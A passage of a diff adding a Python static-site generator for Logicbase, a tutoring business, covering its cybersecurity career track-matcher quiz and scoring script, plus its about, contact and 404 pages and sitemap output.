+            <a class="btn btn-primary" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Pricing PDF</a>
+            <button type="button" class="btn btn-ghost" onclick="copyTrackResult()">Copy Summary</button>
+            <button type="button" class="btn btn-ghost" onclick="window.print()">Print / Save PDF</button>
+          </div>
+          <p id="copyFeedback" class="small no-print" style="margin:10px 0 0; color:#059669; font-weight:600;"></p>
+        </div>
+      </div>
+    </section>"""
+
+    extra_js = """  <script>
+    const TRACK_DATA = {
+      DFIR: { code: "DFIR", title: "Digital Forensics & Incident Response Engineer", color: "#0f172a", sessions: 81, hours: 121.5, capstone: "Operation Midnight Ledger", why: "You naturally think like a digital detective—piecing disk, memory, packet captures, and logs cleanly into accurate attack timelines." },
+      SOC: { code: "SOC", title: "SOC Analyst & Threat Hunter", color: "#0284c7", sessions: 80, hours: 120.0, capstone: "Operation Silent Beacon", why: "You thrive in fast-paced defence—spotting subtle threat signals inside telemetry, tuning detections, and automating alert response." },
+      NET: { code: "NET", title: "Network Security Engineer", color: "#0369a1", sessions: 74, hours: 111.0, capstone: "Operation Fortress Zuma", why: "You enjoy clean infrastructure design—segmenting VLANs, hardening firewall policies, configuring VPNs, and controlling traffic flows." },
+      PEN: { code: "PEN", title: "Authorised Security Assessment & Penetration Tester", color: "#e84c22", sessions: 79, hours: 118.5, capstone: "Operation Red Shield", why: "You love ethical security puzzles—enumerating exposed services methodically and validating weaknesses safely under strict written permission." },
+      APPSEC: { code: "APPSEC", title: "Web & Application Security Engineer", color: "#6c5ce7", sessions: 75, hours: 112.5, capstone: "Operation Iron Vault", why: "You gravitate toward software architecture and source code—catching injection, broken access control, and API logic flaws early." },
+      CLD: { code: "CLD", title: "Cloud & DevSecOps Security Engineer", color: "#059669", sessions: 74, hours: 111.0, capstone: "Operation Nimbus Guard", why: "You prefer modern cloud guardrails—securing IAM identities, Docker containers, Kubernetes clusters, and Infrastructure-as-Code templates." },
+      GRC: { code: "GRC", title: "Governance, Risk, Compliance & Privacy Analyst", color: "#b45309", sessions: 72, hours: 108.0, capstone: "Operation Trust Anchor", why: "You connect security technology to business governance, measurable risk maths, privacy regulations, and audit evidence." }
+    };
+
+    const TRACK_QUESTIONS = [
+      { id: 1, prompt: "When a company laptop acts mysteriously slow after opening a strange email attachment, your first instinct is:", options: [
+        ["A","DFIR","Freeze the system, take a forensic snapshot, and trace every file and memory clue backward to find who broke in."],
+        ["B","SOC","Search live alerts across company laptops and write an automated detection rule so it never slips past again."],
+        ["C","NET","Check firewall and router rules to see what weird external server it contacted and block that traffic cleanly."],
+        ["D","PEN","Ask how the attacker crafted a realistic lure that slipped past defences in the first place."],
+        ["E","APPSEC","Inspect the application or script code that executed the attachment to patch the bug permanently."],
+        ["F","CLD","Check whether cloud IAM keys or container permissions let that process touch cloud storage buckets."],
+        ["G","GRC","Review security training, risk severity, and whether a 72-hour breach report is legally required."]
+      ]},
+      { id: 2, prompt: "Which daily work style gives you the biggest energy boost?", options: [
+        ["A","DFIR","Deep investigative detective work reconstructing exact timelines from digital clues."],
+        ["B","SOC","Fast-paced defending, threat hunting, and automating alert triage with scripts."],
+        ["C","NET","Designing tidy network blueprints, subnets, VLANs, switches, and VPN tunnels."],
+        ["D","PEN","Authorised ethical hacking puzzles—testing locks safely before bad actors find them."],
+        ["E","APPSEC","Reading and fixing software/API code logic alongside engineers."],
+        ["F","CLD","Automating modern cloud guardrails, containers, Kubernetes, and Terraform."],
+        ["G","GRC","Writing crisp policies, quantifying business risk, and auditing compliance evidence."]
+      ]},
+      { id: 3, prompt: "During a group project, friends usually count on you to:", options: [
+        ["A","DFIR","Notice the one subtle clue nobody else spotted until the end."],
+        ["B","SOC","Build a fast checklist or Python shortcut so repetitive work takes 2 minutes instead of 20."],
+        ["C","NET","Draw how every cable, room, and gate connects neatly without traffic jams."],
+        ["D","PEN","Stress-test the rules creatively to see what unintended shortcuts exist."],
+        ["E","APPSEC","Fix the underlying logic flaw cleanly."],
+        ["F","CLD","Configure repeatable cloud environments cleanly from templates."],
+        ["G","GRC","Organise clear expectations, deadlines, and team accountability."]
+      ]},
+      { id: 4, prompt: "Which capstone mission sounds like a project you'd genuinely love to run?", options: [
+        ["A","DFIR","Reconstruct a fintech laptop, packet capture, and memory breach down to Patient Zero."],
+        ["B","SOC","Hunt a stealthy 90-second malware beacon and automate instant alert response."],
+        ["C","NET","Segment a flat enterprise network into a hardened DMZ fortress."],
+        ["D","PEN","Execute a scoped authorised security test against exposed company services."],
+        ["E","APPSEC","Patch SQL injection, broken access control, and API token leaks inside app code."],
+        ["F","CLD","Lock down exposed cloud storage, IAM roles, Docker containers, and Terraform."],
+        ["G","GRC","Lead an ISO 27001, PCI DSS, privacy breach, and vendor contract governance audit."]
+      ]},
+      { id: 5, prompt: "How much do you enjoy working with code, scripts, or configuration?", options: [
+        ["A","APPSEC","Love reading application source code and hunting subtle logic flaws."],
+        ["B","SOC","Happy scripting Python automations and search queries for live log analysis."],
+        ["C","CLD","Prefer cloud YAML/Terraform configs, containers, and policy-as-code."],
+        ["D","PEN","Like writing short test scripts and probing web/network inputs."],
+        ["E","DFIR","Comfortable parsing forensic logs and binary artifacts when tracing evidence."],
+        ["F","NET","Prefer router/switch CLIs, Packet Tracer, and network traffic analysis."],
+        ["G","GRC","Prefer business risk, legal privacy frameworks, and audits over heavy coding."]
+      ]},
+      { id: 6, prompt: "When you read a major cyber breach news story, what makes you shake your head first?", options: [
+        ["A","DFIR","'Why did it take them months to identify Patient Zero and what data left the building?'"],
+        ["B","SOC","'Why didn't the monitoring team spot those weird script commands earlier?'"],
+        ["C","NET","'Why could an office printer reach the core payment database across a flat network?'"],
+        ["D","PEN","'Did nobody run an authorised pre-launch security assessment first?'"],
+        ["E","APPSEC","'Why were developers still letting raw user input hit SQL queries unsafely?'"],
+        ["F","CLD","'How did they leave a cloud bucket public with wildcard admin keys?'"],
+        ["G","GRC","'Why did management ignore missing MFA audits and breach notification deadlines?'"]
+      ]},
+      { id: 7, prompt: "Pick your favourite daily blend of work:", options: [
+        ["A","DFIR","Forensic evidence analysis + timeline reconstruction."],
+        ["B","SOC","Log hunting + detection rules + alert automation."],
+        ["C","NET","Virtual/physical networks, packets & firewalls."],
+        ["D","PEN","Live target enumeration + authorised validation testing."],
+        ["E","APPSEC","Software engineering + secure code fixes."],
+        ["F","CLD","Cloud IAM, Docker, Kubernetes & Infrastructure-as-Code."],
+        ["G","GRC","Risk frameworks, compliance standards, privacy & auditing."]
+      ]},
+      { id: 8, prompt: "Which everyday metaphor clicks most naturally with how your brain works?", options: [
+        ["A","DFIR","Crime-scene forensic detective dusting fingerprints."],
+        ["B","SOC","Air-traffic controller spotting rogue blips on radar."],
+        ["C","NET","City highway engineer designing toll gates & roundabouts."],
+        ["D","PEN","Vault locksmith testing bank doors with written permission."],
+        ["E","APPSEC","Structural engineer fixing cracks inside building blueprints."],
+        ["F","CLD","Modern skyscraper operations & smart badge architect."],
+        ["G","GRC","Independent safety inspector pricing risk & enforcing standards."]
+      ]},
+      { id: 9, prompt: "When a company launches a new payment app, which question hits your mind immediately?", options: [
+        ["A","DFIR","'Are diagnostic logs retained cleanly so we can reconstruct an incident if needed?'"],
+        ["B","SOC","'Will login anomalies and API spikes feed straight into live alerts?'"],
+        ["C","NET","'Is the app isolated inside a segmented network zone away from staff Wi-Fi?'"],
+        ["D","PEN","'Can an authorised tester abuse password resets or exposed ports before launch?'"],
+        ["E","APPSEC","'Did engineers validate inputs and check user ownership on every API endpoint?'"],
+        ["F","CLD","'Are cloud buckets blocked from public access and containers running least-privilege?'"],
+        ["G","GRC","'Was a privacy impact assessment completed with a clear breach response plan?'"]
+      ]},
+      { id: 10, prompt: "What kind of weekend hands-on project sounds MOST fun?", options: [
+        ["A","DFIR","Recovering deleted evidence from a suspect disk and memory capture."],
+        ["B","SOC","Hunting encoded commands across 25,000 log events and tuning Sigma rules."],
+        ["C","NET","Wiring multi-VLAN switches, VPN tunnels, and firewall rules in Packet Tracer."],
+        ["D","PEN","Enumerating services safely under a scoped brief and documenting findings."],
+        ["E","APPSEC","Catching hidden web/API flaws in code and writing clean automated tests."],
+        ["F","CLD","Hardening IAM policies, Dockerfiles, Kubernetes YAML, and Terraform configs."],
+        ["G","GRC","Auditing access exports, mapping ISO 27001 controls, and briefing executive risk."]
+      ]},
+      { id: 11, prompt: "Which workplace strength feels closest to how you handle pressure?", options: [
+        ["A","DFIR","Calmly piecing facts together step by step until the full story clicks."],
+        ["B","SOC","Rapidly filtering noise from real signal and automating repeatable checks."],
+        ["C","NET","Keeping critical routes and perimeter gates tidy and well-documented."],
+        ["D","PEN","Thinking laterally to question assumptions other people overlook."],
+        ["E","APPSEC","Debugging subtle root causes inside application logic."],
+        ["F","CLD","Enforcing clean template-driven guardrails across cloud systems."],
+        ["G","GRC","Keeping the big picture, deadlines, and compliance accountability clear."]
+      ]},
+      { id: 12, prompt: "Fast-forward a year into cybersecurity — which shout-out would make you proudest?", options: [
+        ["A","DFIR","'Your forensic timeline found Patient Zero before backups were touched!'"],
+        ["B","SOC","'Your detection rule and playbook cut alert triage time by 84%!'"],
+        ["C","NET","'Zero lateral spread across departments thanks to your VLAN & firewall redesign!'"],
+        ["D","PEN","'Your pre-launch test caught a critical flaw before attackers ever saw it!'"],
+        ["E","APPSEC","'Every release shipped cleanly with zero critical OWASP bugs!'"],
+        ["F","CLD","'Our Kubernetes and Terraform cloud rollout passed every IAM guardrail check!'"],
+        ["G","GRC","'We passed our ISO 27001 and privacy audits with zero major findings!'"]
+      ]}
+    ];
+
+    function computeTrackMatch(picks, pacePerWeek) {
+      const counts = { DFIR: 0, SOC: 0, NET: 0, PEN: 0, APPSEC: 0, CLD: 0, GRC: 0 };
+      (picks || []).forEach(c => { if (Object.prototype.hasOwnProperty.call(counts, c)) counts[c] += 1; });
+      const order = ["DFIR", "SOC", "NET", "PEN", "APPSEC", "CLD", "GRC"];
+      const sorted = order.map(code => ({
+        code,
+        score: counts[code],
+        pct: Math.round((counts[code] / 12) * 100)
+      })).sort((a, b) => b.score - a.score || order.indexOf(a.code) - order.indexOf(b.code));
+      const top = sorted[0];
+      const runnerUp = sorted[1];
+      const meta = TRACK_DATA[top.code];
+      const pace = Math.max(1, parseInt(pacePerWeek, 10) || 2);
+      const weeks = Math.ceil(meta.sessions / pace);
+      const months = Math.max(1, Math.round(weeks / 4.3));
+      const cluster = sorted.filter(x => (top.score - x.score) <= 1 && x.score >= 2).length;
+      return { primary: top, meta, runnerUp, runnerUpMeta: TRACK_DATA[runnerUp.code], sorted, multiTrackBalance: cluster >= 3 || top.score <= 3, pace, weeks, months };
+    }
+
+    function renderQuestions() {
+      const container = document.getElementById("questionsContainer");
+      if (!container) return;
+      container.innerHTML = TRACK_QUESTIONS.map(q => `
+        <div class="selector-q" id="qcard-${q.id}">
+          <fieldset>
+            <legend>${q.id}. ${q.prompt}</legend>
+            <div class="selector-opts">
+              ${q.options.map(([letter, track, text]) => `
+                <label class="selector-opt" for="q${q.id}-${letter}">
+                  <input id="q${q.id}-${letter}" type="radio" name="sq${q.id}" value="${track}" />
+                  <span><strong>${letter})</strong> ${text}</span>
+                </label>
+              `).join("")}
+            </div>
+          </fieldset>
+        </div>
+      `).join("");
+    }
+
+    let latestSummaryText = "";
+
+    function updateAnsweredCount() {
+      let count = 0;
+      for (let i = 1; i <= 12; i++) {
+        if (document.querySelector('input[name="sq' + i + '"]:checked')) count += 1;
+      }
+      const el = document.getElementById("answeredLabel");
+      if (el) el.textContent = `${count} / 12 Questions Answered`;
+    }
+
+    function resetTrackSelector() {
+      document.querySelectorAll('#track-selector-form input[type="radio"]').forEach(el => { el.checked = false; });
+      document.querySelectorAll('.selector-q').forEach(el => el.classList.remove("missing"));
+      document.getElementById("selectorError").textContent = "";
+      document.getElementById("resultCard").classList.remove("show");
+      document.getElementById("copyFeedback").textContent = "";
+      updateAnsweredCount();
+    }
+
+    function copyTrackResult() {
+      if (!latestSummaryText) return;
+      const fb = document.getElementById("copyFeedback");
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(latestSummaryText).then(() => { fb.textContent = "Copied match summary to clipboard!"; });
+      } else {
+        const ta = document.createElement("textarea"); ta.value = latestSummaryText; document.body.appendChild(ta); ta.select();
+        document.execCommand("copy"); document.body.removeChild(ta);
+        fb.textContent = "Copied match summary to clipboard!";
+      }
+    }
+
+    renderQuestions();
+    document.getElementById("questionsContainer").addEventListener("change", updateAnsweredCount);
+
+    document.getElementById("track-selector-form").addEventListener("submit", (e) => {
+      e.preventDefault();
+      document.querySelectorAll(".selector-q").forEach(el => el.classList.remove("missing"));
+      const err = document.getElementById("selectorError");
+      err.textContent = "";
+
+      const picks = [];
+      let firstMissing = null;
+      for (let i = 1; i <= 12; i++) {
+        const chosen = document.querySelector('input[name="sq' + i + '"]:checked');
+        if (!chosen) {
+          const card = document.getElementById("qcard-" + i);
+          card.classList.add("missing");
+          if (!firstMissing) firstMissing = card;
+        } else {
+          picks.push(chosen.value);
+        }
+      }
+      if (firstMissing) {
+        err.textContent = "Please answer every highlighted question so your track match is accurate.";
+        firstMissing.scrollIntoView({ behavior: "smooth", block: "center" });
+        return;
+      }
+
+      const goal = document.getElementById("matcher-goal").value;
+      const pace = document.getElementById("matcher-pace").value;
+      const res = computeTrackMatch(picks, pace);
+
+      document.getElementById("resultGoalBadge").textContent = goal;
+      const banner = document.getElementById("matchBanner");
+      banner.style.background = res.meta.color;
+      document.getElementById("matchPill").textContent =
+        `TOP MATCH: [${res.meta.code}] · ${res.primary.score}/12 (${res.primary.pct}%)` +
+        (res.multiTrackBalance ? " · Strong Multi-Track Fit" : "");
+      document.getElementById("matchTitle").textContent = `[${res.meta.code}] ${res.meta.title}`;
+      document.getElementById("matchWhy").textContent = res.meta.why;
+
+      document.getElementById("metricSessions").textContent = `${res.meta.sessions} × 90m (${res.meta.hours} live hrs)`;
+      document.getElementById("metricDuration").textContent = `~${res.weeks} wks (~${res.months} mos @ ${res.pace}/wk)`;
+      document.getElementById("metricCapstone").textContent = res.meta.capstone;
+      document.getElementById("metricStart").textContent =
+        goal === "ISC2 CC Exam Prep + Career" ? "Trial Session -> Dedicated 23-Session ISC2 CC + Track Credit" : "45-Min Hands-On Trial Session -> M00-S01";
+
+      document.getElementById("compatBars").innerHTML = res.sorted.map(item => `
+        <div class="compat-bar-row">
+          <strong>[${item.code}]</strong>
+          <div class="compat-track"><div class="compat-fill" style="width:${Math.max(4, item.pct)}%; background:${TRACK_DATA[item.code].color};"></div></div>
+          <span>${item.score}/12</span>
+        </div>
+      `).join("");
+
+      document.getElementById("runnerUpNote").innerHTML =
+        `<strong>Strong Runner-Up:</strong> [${res.runnerUpMeta.code}] ${res.runnerUpMeta.title} (${res.runnerUp.score}/12). Remember: every track shares the exact same 59-session Core first, so your final choice stays flexible until Session 59.`;
+
+      document.getElementById("bookMatchBtn").href = `contact.html?topic=cyber&track=${encodeURIComponent(res.meta.code)}`;
+      const waMsg = `Hi Adewale, I completed the Logicbase Track Matcher. My goal is "${goal}" and my top match is [${res.meta.code}] ${res.meta.title} (${res.primary.score}/12). I'd love to book a 45-minute hands-on Cybersecurity Trial Session!`;
+      document.getElementById("whatsappBookBtn").href = `https://wa.me/+2347069032691?text=${encodeURIComponent(waMsg)}`;
+
+      latestSummaryText = [
+        "Logicbase Cybersecurity Track Compatibility Result",
+        `Goal: ${goal} | Pace: ${res.pace} × 90-min/wk`,
+        `Top Match: [${res.meta.code}] ${res.meta.title} (${res.primary.score}/12, ${res.primary.pct}%)`,
+        `Runner-Up: [${res.runnerUpMeta.code}] ${res.runnerUpMeta.title} (${res.runnerUp.score}/12)`,
+        `Estimated Duration: ~${res.months} months (${res.meta.sessions} sessions total)`
+      ].join("\\n");
+
+      const resultEl = document.getElementById("resultCard");
+      resultEl.classList.add("show");
+      resultEl.scrollIntoView({ behavior: "smooth", block: "start" });
+    });
+  </script>"""
+    return _render_page(
+        slug="track-selector.html",
+        title="Cybersecurity Career Track Matcher | Logicbase",
+        description="Answer 12 plain-English scenario questions to discover which of Logicbase's 7 1-to-1 Cybersecurity Specialisations fits you best.",
+        body_html=body,
+        schemas=schemas,
+        extra_scripts=extra_js,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 8. ABOUT, METHODOLOGY & ETHICS (about.html)
+# ---------------------------------------------------------------------------
+def page_about() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "Person",
+            "name": "Adewale",
+            "jobTitle": "Software Engineer & 1-to-1 Cybersecurity Educator",
+            "worksFor": {"@type": "Organization", "name": "Logicbase Software & Educational Services", "url": f"{BASE_URL}/"},
+        },
+        _breadcrumb("About & Philosophy", "about.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span> <span>About &amp; Philosophy</span>
+        </nav>
+        <span class="status-badge available">Software Engineer &middot; ISC2 CC &middot; Teaching 1-to-1 Since 2015</span>
+        <h1>Meet Adewale &amp; the Logicbase Teaching Standard</h1>
+        <p class="lede">Building reliable software systems and mentoring learners 1-to-1 worldwide with plain-English clarity and real hands-on labs.</p>
+      </div>
+    </section>
+
+    <section class="section alt founder-section">
+      <div class="container split">
+        <div class="founder-image reveal">
+          <picture>
+            <source srcset="assets/founder-photo.webp" type="image/webp" />
+            <img src="assets/founder-photo.png" alt="Adewale, Software Engineer and Instructor at Logicbase" class="founder-photo" width="720" height="720" fetchpriority="high" />
+          </picture>
+        </div>
+
+        <div class="reveal">
+          <p class="eyebrow">Founder &amp; Lead Instructor</p>
+          <h2>Adewale</h2>
+          <p class="tag">Software Engineer &middot; Cybersecurity Educator &middot; Chess Mentor</p>
+          <p>Adewale began teaching chess and strategic games 1-to-1 in 2015 while building real software systems. Coaching one student at a time for over a decade made one truth unmistakable: <strong>passive watching never builds skill—doing does.</strong></p>
+          <p>Today, holding the <strong>ISC2 Certified in Cybersecurity (CC)</strong> credential alongside hands-on software engineering experience, he brings that exact lab-first craft to learners globally: beginners starting from scratch, university students untangling hard technical modules, and professionals pivoting into security.</p>
+          <div class="cta">
+            <a class="btn btn-primary" href="cybersecurity.html">Explore Cybersecurity Labs</a>
+            <a class="btn btn-orange" href="contact.html">Book a Trial or Project Call</a>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Trust &amp; Safe Lab Policy</p>
+          <h2>How we guarantee safety, quality &amp; ethical practice</h2>
+        </div>
+
+        <div class="pillars reveal">
+          <div class="pillar">
+            <h3>Strictly Authorised &amp; Offline</h3>
+            <p>Every security test runs solely against local loopback apps, custom virtual topologies, and curated evidence bundles inside your own isolated lab environment—never public targets.</p>
+          </div>
+          <div class="pillar">
+            <h3>No Hidden Paywalls</h3>
+            <p>We never tie learning progress to external $40/month sandbox subscriptions. Tools like Kali Linux, Wireshark, Packet Tracer, OpenSSL, and Python run cleanly on your laptop.</p>
+          </div>
+          <div class="pillar">
+            <h3>Offline Continuity</h3>
+            <p>Every session concludes with a branded cheat sheet PDF, reproducible lab assets, and a self-check assessment so your learning compounds even offline.</p>
+          </div>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="about.html",
+        title="About Adewale & Teaching Method | Logicbase",
+        description="Meet Adewale—software engineer, ISC2 CC practitioner, and private 1-to-1 educator since 2015—plus Logicbase's strict offline, authorised lab policy.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 9. CONTACT & BOOKING (contact.html)
+# ---------------------------------------------------------------------------
+def page_contact() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "ContactPage",
+            "name": "Book a 45-Minute Trial or Project Call | Logicbase",
+            "url": f"{BASE_URL}/contact.html",
+        },
+        {
+            "@context": "https://schema.org",
+            "@type": "FAQPage",
+            "mainEntity": [
+                {
+                    "@type": "Question",
+                    "name": "What happens during the 45-minute Cybersecurity Trial Session?",
+                    "acceptedAnswer": {
+                        "@type": "Answer",
+                        "text": "Zero software installs are required. We inspect your goals, explain one core attack model, let you drive a live browser-based 3-clue investigation over screen share, match your career track, and agree your exact starting point."
+                    },
+                },
+                {
+                    "@type": "Question",
+                    "name": "Do you teach students outside Nigeria?",
+                    "acceptedAnswer": {
+                        "@type": "Answer",
+                        "text": "Yes. Live 1-to-1 webcam sessions are scheduled globally across UK, Europe, US/Canada, and West African timezones. International learners can request USD or GBP module/tier rates directly."
+                    },
+                },
+            ],
+        },
+        _breadcrumb("Book Trial / Contact", "contact.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span> <span>Book Trial &amp; Contact</span>
+        </nav>
+        <span class="status-badge available">Worldwide 1-to-1 Scheduling &middot; Email &amp; WhatsApp</span>
+        <h1>Book Your 45-Minute Hands-On Trial or Project Call</h1>
+        <p class="lede">Whether you are starting cybersecurity from zero, preparing for ISC2 CC, booking university coursework help, starting 1-to-1 chess, or planning a software build—reach out directly below.</p>
+      </div>
+    </section>
+
+    <section class="section alt">
+      <div class="container split">
+        <div class="reveal">
+          <p class="eyebrow">Direct Channels</p>
+          <h2>Let's connect across timezones.</h2>
+          <p><strong>What happens on a 45-min Cybersecurity Trial:</strong> Zero software downloads beforehand. You share screen, solve a real 3-clue beginner investigation yourself, test how normal sessions feel, and get an honest starting plan.</p>
+
+          <div class="contact-meta" style="margin: 18px 0;">
+            <p>Email: <a href="mailto:admin@baselogic.dev">admin@baselogic.dev</a></p>
+            <p>WhatsApp: <a href="https://wa.me/+2347069032691?text=Hi%20Adewale%2C%20I%27d%20like%20to%20enquire%20about%20Logicbase%201-to-1%20coaching%20%2F%20projects." target="_blank" rel="noreferrer">Message Adewale on WhatsApp &rarr;</a></p>
+          </div>
+
+          <div class="tz-box">
+            <strong style="display:block; margin-bottom:6px; color:var(--primary);">Live Coaching Hours in Your Timezone</strong>
+            <p class="small" id="local-timezone-hours" style="margin:0;">Core live coaching runs 09:00–21:00 WAT (UTC+1), matching morning/afternoon US &amp; Canada and daytime/evening UK &amp; Europe.</p>
+          </div>
+
+          <div class="pillar" style="margin-top:16px;">
+            <h3>Local (NGN) &amp; Global (USD / GBP) Rates</h3>
+            <p class="small" style="margin:0;">Download our <a class="link" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">NGN Programme &amp; Pricing PDF</a>, or mention your country/timezone in the form for tailored international USD/GBP 1-to-1 rates.</p>
+          </div>
+        </div>
+
+        <form class="contact-form reveal" id="contact-form">
+          <div>
+            <label for="contact-name">Full Name</label>
+            <input id="contact-name" type="text" name="name" placeholder="Your full name" autocomplete="name" required />
+          </div>
+          <div>
+            <label for="contact-email">Email</label>
+            <input id="contact-email" type="email" name="email" placeholder="you@example.com" autocomplete="email" required />
+          </div>
+          <div>
+            <label for="contact-timezone">Country / Timezone (helps us suggest matching live slots)</label>
+            <input id="contact-timezone" type="text" name="timezone" placeholder="e.g., Lagos (WAT), London (GMT), Toronto (EST)" />
+          </div>
+          <fieldset class="intent-fieldset">
+            <legend>I'm interested in:</legend>
+            <div class="intent-options">
+              <label class="intent-label" for="intent-cyber">
+                <input id="intent-cyber" type="radio" name="intent" value="cyber" required />
+                <span>Cybersecurity, Networking &amp; Linux (45-Min Live Trial)</span>
+              </label>
+              <label class="intent-label" for="intent-isc2">
+                <input id="intent-isc2" type="radio" name="intent" value="isc2" required />
+                <span>ISC2 CC 23-Session Exam Prep (45-Min Live Trial)</span>
+              </label>
+              <label class="intent-label" for="intent-uni">
+                <input id="intent-uni" type="radio" name="intent" value="uni" required />
+                <span>University / College Coursework Support (1-to-1)</span>
+              </label>
+              <label class="intent-label" for="intent-chess">
+                <input id="intent-chess" type="radio" name="intent" value="chess" required />
+                <span>Chess, Board Games &amp; Young Learners (1-to-1)</span>
+              </label>
+              <label class="intent-label" for="intent-upcoming">
+                <input id="intent-upcoming" type="radio" name="intent" value="upcoming" required />
+                <span>Upcoming 1-to-1 Courses Waitlist (SWE / Python / JS)</span>
+              </label>
+              <label class="intent-label" for="intent-software">
+                <input id="intent-software" type="radio" name="intent" value="software" required />
+                <span>Custom Software Development Project</span>
+              </label>
+            </div>
+          </fieldset>
+          <div>
+            <label for="contact-message">Message / Goals</label>
+            <textarea id="contact-message" name="message" rows="4" placeholder="Share your background, preferred days/times, or project brief" required></textarea>
+          </div>
+          <button class="btn btn-primary" type="submit">Send Message</button>
+          <p class="form-note" id="form-status" aria-live="polite">Strictly 1-to-1 coaching &middot; I respond within one business day.</p>
+        </form>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="contact.html",
+        title="Book 45-Min Trial or Project Call | Logicbase",
+        description="Book a 45-minute hands-on 1-to-1 Cybersecurity trial, ISC2 CC prep, Chess coaching, or Software Engineering project call across global timezones.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 10. 404 PAGE (404.html)
+# ---------------------------------------------------------------------------
+def page_404() -> str:
+    body = """    <section class="page-hero">
+      <div class="container" style="text-align:center; padding: 36px 0;">
+        <p class="eyebrow eyebrow-orange">404 &middot; Page Not Found</p>
+        <h1>This route does not exist</h1>
+        <p class="lede">The page may have moved during our upgrade to a multi-page academy layout.</p>
+        <div class="cta" style="justify-content:center;">
+          <a class="btn btn-primary" href="index.html">Back to Home</a>
+          <a class="btn btn-ghost" href="cybersecurity.html">Cybersecurity Academy</a>
+          <a class="btn btn-ghost" href="track-selector.html">Track Matcher</a>
+          <a class="btn btn-orange" href="contact.html">Contact Us</a>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="404.html",
+        title="Page Not Found | Logicbase",
+        description="The requested Logicbase page was not found.",
+        body_html=body,
+        robots="noindex, follow",
+    )
+
+
+def main() -> int:
+    pages = {
+        "index.html": page_index(),
+        "cybersecurity.html": page_cybersecurity(),
+        "isc2-cc.html": page_isc2_cc(),
+        "courses.html": page_courses(),
+        "chess-and-strategy.html": page_chess(),
+        "software.html": page_software(),
+        "track-selector.html": page_track_selector(),
+        "about.html": page_about(),
+        "contact.html": page_contact(),
+        "404.html": page_404(),
+    }
+
+    for fname, content in pages.items():
+        with open(os.path.join(SITE_DIR, fname), "w", encoding="utf-8") as f:
+            f.write(content)
+        print(f"WROTE {fname} ({len(content)} bytes)")
+
+    # Write robots.txt
+    robots_txt = f"User-agent: *\nAllow: /\n\nSitemap: {BASE_URL}/sitemap.xml\n"
+    with open(os.path.join(SITE_DIR, "robots.txt"), "w", encoding="utf-8") as f:
+        f.write(robots_txt)
+
+    # Write sitemap.xml (excluding 404.html)
+    url_entries = []
+    for fname in pages:
+        if fname == "404.html":
+            continue
+        loc = f"{BASE_URL}/" if fname == "index.html" else f"{BASE_URL}/{fname}"
+        prio = "1.0" if fname == "index.html" else ("0.9" if fname in {"cybersecurity.html", "isc2-cc.html", "track-selector.html"} else "0.8")
+        url_entries.append(
+            f"  <url>\n    <loc>{loc}</loc>\n    <lastmod>{TODAY_ISO}</lastmod>\n    <priority>{prio}</priority>\n  </url>"
+        )
+    sitemap_xml = (
+        '<?xml version="1.0" encoding="UTF-8"?>\n'
+        '<urlset xmlns="http://www.sitemaps.org/schemas/sitemap/0.9">\n'
+        + "\n".join(url_entries)
+        + "\n</urlset>\n"
+    )
+    with open(os.path.join(SITE_DIR, "sitemap.xml"), "w", encoding="utf-8") as f:
+        f.write(sitemap_xml)
+
+    print("WROTE robots.txt + sitemap.xml")
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
